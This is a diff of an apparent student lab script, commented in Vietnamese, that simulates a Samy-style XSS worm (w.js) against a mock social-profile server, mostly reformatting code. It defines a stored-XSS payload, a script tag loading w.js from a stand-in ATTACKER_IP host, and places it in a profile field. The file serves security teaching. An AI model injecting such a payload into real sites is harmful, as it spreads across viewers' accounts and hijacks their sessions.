@@ -31,7 +31,7 @@
   var WORM_PAYLOAD = "<script src=http://ATTACKER_IP:8000/w.js></" + "script>";
 
   // Mã sinh viên dùng trong nội dung "About me" (theo đề bài).
-  var MSV = "23001918"; // Nguyễn Đức Quang — thành viên nhóm
+  var MSV = "23001927"; // Nguyễn Đức Quang — thành viên nhóm
 
   // ------------------------------------------------------------------
   // 1) MÁY CHỦ GIẢ LẬP — thay cho ứng dụng web thật
@@ -42,9 +42,27 @@
 
     // Cơ sở dữ liệu hồ sơ giả lập
     profiles: {
-      samy:  { name: "Samy (attacker)", about: "", brief: WORM_PAYLOAD, friends: [], infected: true },
-      alice: { name: "Alice (victim)",  about: "Xin chào, tôi là Alice.", brief: "Sinh viên năm 3", friends: [], infected: false },
-      boby:  { name: "Boby (victim)",   about: "Tôi thích bóng đá.",      brief: "Fan MU",          friends: [], infected: false }
+      samy: {
+        name: "Samy (attacker)",
+        about: "",
+        brief: WORM_PAYLOAD,
+        friends: [],
+        infected: true,
+      },
+      alice: {
+        name: "Alice (victim)",
+        about: "Xin chào, tôi là Alice.",
+        brief: "Sinh viên năm 3",
+        friends: [],
+        infected: false,
+      },
+      boby: {
+        name: "Boby (victim)",
+        about: "Tôi thích bóng đá.",
+        brief: "Fan MU",
+        friends: [],
+        infected: false,
+      },
     },
 
     getSecurityToken: function () {
@@ -66,7 +84,7 @@
       if (fields.about !== undefined) p.about = fields.about;
       if (fields.brief !== undefined) p.brief = fields.brief;
       log("   [mock] POST (giả) sửa profile của '" + viewer + "'");
-    }
+    },
   };
 
   // ------------------------------------------------------------------
@@ -124,7 +142,9 @@
     log("   - friends : " + JSON.stringify(mockServer.profiles[victimId].friends));
     log("   - about   : " + mockServer.profiles[victimId].about);
     log("   - brief   : " + mockServer.profiles[victimId].brief);
-    log("   - infected: " + mockServer.profiles[victimId].infected + "  (chỉ cờ giả lập trong bộ nhớ)");
+    log(
+      "   - infected: " + mockServer.profiles[victimId].infected + "  (chỉ cờ giả lập trong bộ nhớ)"
+    );
   }
 
   // ------------------------------------------------------------------
@@ -135,7 +155,9 @@
   function explainPropagation(fromVictim) {
     banner("GIẢI THÍCH LAN TRUYỀN (chỉ log, không thực thi)");
     log("Hồ sơ '" + fromVictim + "' hiện mang payload trong Brief Description.");
-    log("=> Trên app THẬT, bất kỳ ai xem '" + fromVictim + "' sẽ tải lại w.js và lặp lại chu trình.");
+    log(
+      "=> Trên app THẬT, bất kỳ ai xem '" + fromVictim + "' sẽ tải lại w.js và lặp lại chu trình."
+    );
     log("=> Trong mô phỏng này, ta KHÔNG tự động làm điều đó để tránh phát tán.");
   }
 
@@ -144,7 +166,13 @@
   // ------------------------------------------------------------------
   function runDemo() {
     banner("BẮT ĐẦU DEMO MÔ PHỎNG w.js (SIMULATION ONLY)");
-    log("Payload link-based minh họa: " + WORM_PAYLOAD + "  (độ dài " + WORM_PAYLOAD.length + " ký tự mẫu)");
+    log(
+      "Payload link-based minh họa: " +
+        WORM_PAYLOAD +
+        "  (độ dài " +
+        WORM_PAYLOAD.length +
+        " ký tự mẫu)"
+    );
     simulateWormOnVictim("alice", "samy");
     explainPropagation("alice");
     banner("KẾT THÚC DEMO — không có request thật nào được gửi");
@@ -153,7 +181,11 @@
 
   // Xuất API để gọi thủ công trong Console trình duyệt
   if (typeof window !== "undefined") {
-    window.wjsDemo = { runDemo: runDemo, simulateWormOnVictim: simulateWormOnVictim, mockServer: mockServer };
+    window.wjsDemo = {
+      runDemo: runDemo,
+      simulateWormOnVictim: simulateWormOnVictim,
+      mockServer: mockServer,
+    };
     log("[w.js] Đã nạp mô hình mô phỏng. Gõ: wjsDemo.runDemo()");
   }
 
